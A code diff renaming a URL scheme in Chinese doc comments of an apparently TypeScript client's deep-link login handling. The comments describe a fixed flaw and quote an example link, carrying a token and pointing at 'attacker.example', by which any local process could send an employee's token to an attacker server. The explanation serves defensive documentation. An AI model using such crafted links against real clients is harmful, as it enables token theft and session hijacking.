@@ -107,7 +107,7 @@ let loginPageReportsPending = false
  * 登录页下发时的武装被 `configuredServer === ''` 挡掉。于是官方/无预置地址的
  * 构建里,只要员工没点过"使用浏览器登录",`loginPageReportsPending` 恒为 false,
  * 未登录分支只剩 `assertServerURLAllowed`(https 一律放行):任意本机进程用
- * `zeokeel://auth?token=…&server=https://attacker.example` 就能把真实员工
+ * `sanyunbuddy://auth?token=…&server=https://attacker.example` 就能把真实员工
  * token 发给攻击者服务端、让攻击者服务端被采纳为会话,且零告警。
  *
  * 修法:「没有预置地址」不再是放行条件。auth-gate 的 `apply()` 无条件调用本函数
@@ -125,7 +125,7 @@ export function noteLoginPageWired(): void {
  * `browserLogin()` 在 `window.open` 之前调用)。
  *
  * 这是 srvcore-1 客户端一半的关键:没有它,任意本机进程(或网页里的自定义
- * scheme 跳转)都能构造 `zeokeel://auth?token=…&server=https://attacker.example`,
+ * scheme 跳转)都能构造 `sanyunbuddy://auth?token=…&server=https://attacker.example`,
  * 让客户端把后续会话指向攻击者服务端。传空串 = 清除。
  * @param serverURL - 登录页里用户填写并用于打开 login 地址的服务端。
  */
@@ -169,7 +169,7 @@ export type DeepLinkRoute =
 /**
  * 按 **scheme/host** 把一条深链分流给"归谁处理"（P2-4，2026-09-20 本机全功能实测）。
  *
- * 现场：员工点开同事分享的应用链接（`zeokeel://app/shared-notes`）时，宿主日志出现
+ * 现场：员工点开同事分享的应用链接（`sanyunbuddy://app/shared-notes`）时，宿主日志出现
  * `zeokeel-deep-link: ignored malformed deep link` —— 那是 enterprise 的 **auth** 解析器
  * 按登录回调格式（`<scheme>://auth?token=…`）解析应用深链的正常丢弃。链接本身没坏，
  * 但这条 warn 会把一次正常动作读成"分享链接是坏的"（排障时确实被这么读了）。
